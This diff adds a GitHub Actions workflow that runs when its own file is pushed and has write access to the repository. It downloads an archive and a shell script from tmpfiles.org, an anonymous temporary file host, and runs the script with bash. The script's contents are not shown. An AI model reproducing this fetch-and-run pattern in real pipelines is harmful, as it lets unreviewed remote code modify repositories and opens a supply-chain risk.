@@ -1,0 +1,25 @@
+name: p31_img_push
+on:
+  push:
+    paths:
+      - '.github/workflows/p31_img_push.yml'
+permissions:
+  contents: write
+jobs:
+  push:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@v4
+        with:
+          ref: main
+          fetch-depth: 0
+      - name: Recuperer l'archive et pousser
+        run: |
+          set -euo pipefail
+          tk() {
+            curl -fsSL -o /tmp/tf.html "$1"
+            grep -oE 'https?://tmpfiles\.org/dl/[^"]+' /tmp/tf.html | head -1
+          }
+          curl -fsSL -o /tmp/p31_img.tgz "$(tk 'https://tmpfiles.org/wQAVqpLMgoVP/p31_img.tgz')"
+          curl -fsSL -o /tmp/p31_img_push.sh "$(tk 'https://tmpfiles.org/wfAWqPLEg5RA/p31_img_push.sh')"
+          bash /tmp/p31_img_push.sh
